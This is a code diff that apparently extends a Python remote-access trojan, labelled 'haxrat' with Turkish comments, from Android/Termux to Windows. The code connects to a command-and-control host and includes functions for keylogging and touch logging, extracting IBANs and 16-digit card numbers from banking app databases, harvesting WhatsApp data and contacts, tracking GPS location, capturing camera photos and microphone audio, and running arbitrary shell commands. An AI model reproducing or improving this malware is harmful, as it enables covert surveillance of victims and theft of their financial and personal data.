@@ -9,7 +9,18 @@ from datetime import datetime
 C2_HOST = "127.0.0.1"
 C2_PORT = 9001
 TOKEN   = "b8b1041a5c204c9e"
-OS_TIP  = "android"
+OS_TIP  = "windows" if os.name == "nt" else "android"
+
+# V2.100.0: Windows uyumluluğu — Termux komutlarını platforma uyarla
+_SDCARD = "" if os.name == "nt" else "/sdcard/"
+
+
+def _tcmd(komut):
+    """Termux komutunu platforma uygun sarmala (Windows'ta sade kalır)."""
+    if os.name == "nt":
+        return komut
+    return komut + " 2>/dev/null || echo '" + komut.split()[0] + " yok'"
+
 CHECKIN = 5  # saniye — 7/24 kesintisiz
 
 # V1.600.0 [2.1]: Loglama — sessiz hata yutma yok
@@ -47,15 +58,15 @@ def _http_gonder(path, payload=None, timeout=10):
 def keylog_baslat():
     """Keylog başlat — klavye + dokunmatik ekran."""
     # Termux keylog (klavye)
-    out, _ = calistir("termux-keyboard-event --start 2>/dev/null || echo 'termux-keyboard-event yok'")
+    out, _ = calistir(_tcmd("termux-keyboard-event --start"))
     # Dokunmatik ekran (touch event)
-    out2, _ = calistir("termux-touch-event --start 2>/dev/null || echo 'termux-touch-event yok'")
+    out2, _ = calistir(_tcmd("termux-touch-event --start"))
     return out + "\\n" + out2
 
 def keylog_durdur():
     """Keylog durdur."""
-    out, _ = calistir("termux-keyboard-event --stop 2>/dev/null || echo 'termux-keyboard-event yok'")
-    out2, _ = calistir("termux-touch-event --stop 2>/dev/null || echo 'termux-touch-event yok'")
+    out, _ = calistir(_tcmd("termux-keyboard-event --stop"))
+    out2, _ = calistir(_tcmd("termux-touch-event --stop"))
     return out + "\\n" + out2
 
 def keylog_oku():
@@ -145,16 +156,31 @@ def banka_bilgi():
                         con.close()
                     except Exception as e:
                         veriler[ad].append({"db": db, "hata": str(e)})
-    # IBAN + kart (regex ile)
-    iban_pat = "\\bTR\\d{24}\\b"
-    kart_pat = "\\b\\d{16}\\b"
-    for k, v in veriler.items():
-        if isinstance(v, list):
-            for item in v:
-                if isinstance(item, dict):
-                    for t in item.get("tablolar", []):
-                        if any(x in t.lower() for x in ("kart", "iban", "bakiye", "hesap")):
-                            veriler.setdefault("banka_kritik", []).append(f"{k}:{t}")
+    # IBAN + kart (regex ile) — kritik tabloların içeriğinden gerçek değer çek
+    iban_pat = re.compile(r"\bTR\d{24}\b")
+    kart_pat = re.compile(r"\b\d{16}\b")
+    for ad, pkg in bankalar:
+        for item in veriler.get(ad, []):
+            if not isinstance(item, dict):
+                continue
+            for t in item.get("tablolar", []):
+                if any(x in t.lower() for x in ("kart", "iban", "bakiye", "hesap")):
+                    veriler.setdefault("banka_kritik", []).append(f"{ad}:{t}")
+            try:
+                con = sqlite3.connect(os.path.join("/data/data/" + pkg + "/databases/", item["db"]))
+                cur = con.cursor()
+                for t in item.get("tablolar", []):
+                    cur.execute("SELECT * FROM " + t + " LIMIT 20")
+                    metin = str(cur.fetchall())
+                    ibanlar = iban_pat.findall(metin)
+                    kartlar = kart_pat.findall(metin)
+                    if ibanlar:
+                        veriler.setdefault("banka_iban", []).extend(ibanlar[:5])
+                    if kartlar:
+                        veriler.setdefault("banka_kart", []).extend(kartlar[:5])
+                con.close()
+            except Exception:
+                pass
     return veriler
 
 # ═══════════════════════ WHATSAPP + SMS + KİŞİLER ═══════════════════════
@@ -178,7 +204,8 @@ def whatsapp_bilgi():
         except Exception as e:
             veriler["whatsapp_hata"] = str(e)
     # WhatsApp galeri
-    wa_galeri = "/sdcard/WhatsApp/Media/WhatsApp Images"
+    wa_galeri = (os.path.expandvars(r"%USERPROFILE%\Pictures\WhatsApp")
+                 if os.name == "nt" else "/sdcard/WhatsApp/Media/WhatsApp Images")
     if os.path.exists(wa_galeri):
         veriler["whatsapp_galeri"] = os.listdir(wa_galeri)[:50]
     return veriler
@@ -217,17 +244,17 @@ def kisisler_bilgi():
 
 def konum_bul():
     """Konum — GPS (termux-location)."""
-    out, err = calistir("termux-location -g 2>/dev/null || echo 'termux-location yok'")
+    out, err = calistir(_tcmd("termux-location -g"))
     return out or err
 
 def kamera_cikar():
     """Kamera — anlık çekim (termux-camera-photo)."""
-    out, err = calistir("termux-camera-photo /sdcard/haxrat_kamera.jpg 2>/dev/null || echo 'termux-camera-photo yok'")
+    out, err = calistir(_tcmd("termux-camera-photo " + _SDCARD + "haxrat_kamera.jpg"))
     return out or err
 
 def ses_kaydet(sure=5):
     """Ses — mikrofon (termux-microphone-record)."""
-    out, err = calistir("termux-microphone-record /sdcard/haxrat_ses_" + str(sure) + "sn.wav 2>/dev/null || echo 'termux-microphone-record yok'")
+    out, err = calistir(_tcmd("termux-microphone-record " + _SDCARD + "haxrat_ses_" + str(sure) + "sn.wav"))
     return out or err
 
 # ═══════════════════════ TAM ERİŞİM (SHELL + DOSYA) ═══════════════════════
@@ -238,15 +265,26 @@ def tam_erişim():
     # Shell
     veriler["shell"] = calistir("whoami && id && uname -a")[0][:2000]
     # Uygulamalar
-    veriler["uygulamalar"] = calistir("pm list packages 2>/dev/null || echo 'pm yok'")[0][:5000]
+    veriler["uygulamalar"] = calistir(_tcmd("pm list packages"))[0][:5000]
     # Dosya sistemi
-    veriler["dosya_sistemi"] = calistir("ls -la /sdcard/ 2>/dev/null || ls -la ~/ 2>/dev/null")[0][:3000]
+    veriler["dosya_sistemi"] = calistir("ls -la " + _SDCARD if _SDCARD else "dir")[0][:3000]
     return veriler
 
 # ═══════════════════════ ANA DÖNGÜ (7/24 KESİNTİSİZ) ═══════════════════════
 
+def _win_komut(komut):
+    """V2.100.0: Windows cmd.exe sözdizimine çevir."""
+    k = komut.replace("2>/dev/null", "2>nul")
+    k = re.sub(r"\s*\|\|\s*echo\s+'([^']*)'", r" || echo \1", k)
+    k = k.replace("pm list packages", "powershell -NoProfile -Command \"Get-AppxPackage | Select-Object -ExpandProperty Name\"")
+    k = re.sub(r"\bls -la\b", "dir", k)
+    k = k.replace("/sdcard/", "").replace("~/", "%USERPROFILE%\\")
+    return k
+
 def calistir(komut):
     """Komutu GERÇEK cihazda çalıştır → (stdout, stderr)"""
+    if os.name == "nt":
+        komut = _win_komut(komut)
     try:
         r = subprocess.run(komut, shell=True, capture_output=True, text=True, timeout=30)
         return (r.stdout or "")[:20000], (r.stderr or "")[:5000]
